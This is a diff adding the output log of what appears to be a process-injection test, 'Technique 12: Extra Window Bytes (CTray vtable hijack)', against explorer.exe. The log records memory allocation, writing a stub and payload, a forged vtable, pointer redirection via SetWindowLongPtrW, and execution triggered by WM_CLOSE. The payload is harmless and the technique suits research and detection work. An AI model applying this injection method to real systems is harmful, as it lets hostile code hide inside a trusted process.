@@ -1,0 +1,16 @@
+[*] Technique 12: Extra Window Bytes (CTray vtable hijack)
+[+] payload: print_message (397 bytes)
+[+] Shell_TrayWnd: hwnd=0x00000000000401fe pid=6516 tid=4912
+[+] OpenProcess: success (pid=6516)
+[+] GetWindowLongPtrW(index 0): CTray*=0x7ff6299d3a30
+[+] CTray vtable=0x7ff629930688 AddRef=0x7ff62969d280 Release=0x7ff62969d2a0 WndProc=0x7ff62967e4c0
+[+] VirtualAllocEx code=0x7c0000 (0x1000 bytes, RW -> RX)
+[+] VirtualAllocEx data=0x7d0000 (0x1000 bytes, RW)
+[+] WriteProcessMemory: stub=107 bytes payload=397 bytes at 0x7c0000 (RX)
+[+] WriteProcessMemory: new CTray object=0x7d0000 vtable=0x7d0100 WndProc=stub 0x7c0000 state=0x7d0200
+[+] SetWindowLongPtrW(index 0): 0x7ff6299d3a30 -> 0x7d0000
+[+] PostMessage(WM_CLOSE): queued
+[+] payload completion marker observed (state=DONE) after 0 ms
+[+] SetWindowLongPtrW(index 0) restored: 0x7ff6299d3a30
+[+] Shell_TrayWnd still valid and explorer pid=6516 still running
+[+] verified payload execution via completion marker (explorer has no inherited stdout for print_message)
